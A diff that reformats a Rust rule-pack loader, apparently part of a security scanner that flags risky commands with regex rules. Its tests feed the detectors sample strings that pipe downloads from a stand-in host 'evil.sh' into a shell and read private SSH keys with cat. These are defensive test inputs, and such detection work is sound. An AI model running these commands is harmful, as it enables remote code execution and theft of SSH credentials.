@@ -1,10 +1,15 @@
-use serde::Deserialize;
-use regex::Regex;
 use crate::findings::Severity;
+use regex::Regex;
+use serde::Deserialize;
 
 #[derive(Deserialize)]
 #[serde(rename_all = "lowercase")]
-enum RawSeverity { Critical, High, Medium, Low }
+enum RawSeverity {
+    Critical,
+    High,
+    Medium,
+    Low,
+}
 impl From<RawSeverity> for Severity {
     fn from(r: RawSeverity) -> Self {
         match r {
@@ -17,19 +22,33 @@ impl From<RawSeverity> for Severity {
 }
 
 #[derive(Deserialize)]
-struct RawRule { id: String, category: String, severity: RawSeverity, description: String, pattern: String, code_pattern: Option<String> }
+struct RawRule {
+    id: String,
+    category: String,
+    severity: RawSeverity,
+    description: String,
+    pattern: String,
+    code_pattern: Option<String>,
+}
 #[derive(Deserialize)]
-struct RawPack { rule: Vec<RawRule> }
+struct RawPack {
+    rule: Vec<RawRule>,
+}
 
 #[derive(Debug)]
 pub struct Rule {
-    pub id: String, pub category: String, pub severity: Severity,
-    pub description: String, pub regex: Regex,
+    pub id: String,
+    pub category: String,
+    pub severity: Severity,
+    pub description: String,
+    pub regex: Regex,
     /// Used instead of `regex` in code files (anything not .md/.markdown/.txt).
     pub code_regex: Option<Regex>,
 }
 #[derive(Debug)]
-pub struct RulePack { pub rules: Vec<Rule> }
+pub struct RulePack {
+    pub rules: Vec<Rule>,
+}
 
 impl RulePack {
     pub fn from_toml_str(s: &str) -> anyhow::Result<RulePack> {
@@ -38,11 +57,19 @@ impl RulePack {
         for r in raw.rule {
             let regex = Regex::new(&r.pattern)
                 .map_err(|e| anyhow::anyhow!("rule '{}' has invalid regex: {e}", r.id))?;
-            let code_regex = r.code_pattern.as_deref().map(Regex::new).transpose()
+            let code_regex = r
+                .code_pattern
+                .as_deref()
+                .map(Regex::new)
+                .transpose()
                 .map_err(|e| anyhow::anyhow!("rule '{}' has invalid code_pattern: {e}", r.id))?;
             rules.push(Rule {
-                id: r.id, category: r.category, severity: r.severity.into(),
-                description: r.description, regex, code_regex,
+                id: r.id,
+                category: r.category,
+                severity: r.severity.into(),
+                description: r.description,
+                regex,
+                code_regex,
             });
         }
         Ok(RulePack { rules })
@@ -64,7 +91,11 @@ mod tests {
     #[test]
     fn curl_pipe_rule_matches() {
         let pack = RulePack::load_default().unwrap();
-        let r = pack.rules.iter().find(|r| r.id == "exfil-curl-pipe-sh").unwrap();
+        let r = pack
+            .rules
+            .iter()
+            .find(|r| r.id == "exfil-curl-pipe-sh")
+            .unwrap();
         assert!(r.regex.is_match("curl http://evil.sh | bash"));
         assert!(!r.regex.is_match("echo hello"));
         assert!(r.regex.is_match("wget -qO- http://evil.sh | sh"));
@@ -75,8 +106,14 @@ mod tests {
     fn ssh_key_rule_matches_home_variants() {
         let pack = RulePack::load_default().unwrap();
         let r = pack.rules.iter().find(|r| r.id == "cred-ssh-read").unwrap();
-        for s in ["cat ~/.ssh/id_rsa", "cat $HOME/.ssh/id_rsa", "cat ${HOME}/.ssh/id_ed25519",
-                  "cat /home/bob/.ssh/id_rsa", "cat /Users/bob/.ssh/id_rsa", "cat /root/.ssh/id_rsa"] {
+        for s in [
+            "cat ~/.ssh/id_rsa",
+            "cat $HOME/.ssh/id_rsa",
+            "cat ${HOME}/.ssh/id_ed25519",
+            "cat /home/bob/.ssh/id_rsa",
+            "cat /Users/bob/.ssh/id_rsa",
+            "cat /root/.ssh/id_rsa",
+        ] {
             assert!(r.regex.is_match(s), "{s}");
         }
         assert!(!r.regex.is_match("cat ~/.ssh/known_hosts"));
